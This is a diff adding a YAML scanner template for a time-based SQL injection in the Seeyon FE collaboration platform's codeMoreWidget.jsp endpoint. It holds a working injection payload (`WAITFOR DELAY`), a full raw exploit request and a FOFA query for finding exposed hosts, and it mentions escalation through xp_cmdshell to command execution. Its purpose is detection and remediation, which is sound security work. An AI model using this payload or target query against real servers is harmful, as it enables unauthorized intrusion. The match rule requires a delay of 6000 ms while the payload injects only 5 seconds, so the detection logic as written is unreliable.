@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-0871-2'
+Name: 'Z13-1致远-互联FE协作办公平台-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/common/codeMoreWidget.js%70'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      code=1';1--
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/common/codeMoreWidget.js%70'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      code=1';WAITFOR DELAY '0:0:5'--
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Z13-1致远-互联FE协作办公平台-SQL
+
+  漏洞描述：
+
+  致远互联FE协作办公平台 codeMoreWidget.jsp接口处存在SQL注入漏洞,未经授权攻击者通过利用SQL注入漏洞配合数据库xp_cmdshell可以执行任意命令，从而控制服务器。经过分析与研判，该漏洞利用难度低，建议尽快修复。
+
+  网站图片：
+
+  fofa语法：
+
+  body="li_plugins_download"
+
+  漏洞复现：
+
+  payload：
+
+  POST /common/codeMoreWidget.js%70 HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Type: application/x-www-form-urlencoded
+  Connection: close
+
+  code=1';WAITFOR DELAY '0:0:5'--
+
+  效果图：
+
+  延时5秒
+
+  修复建议：
+
+  关闭互联网暴露面或接口设置访问权限
+
+  升级至安全版本
+  【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-17918）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
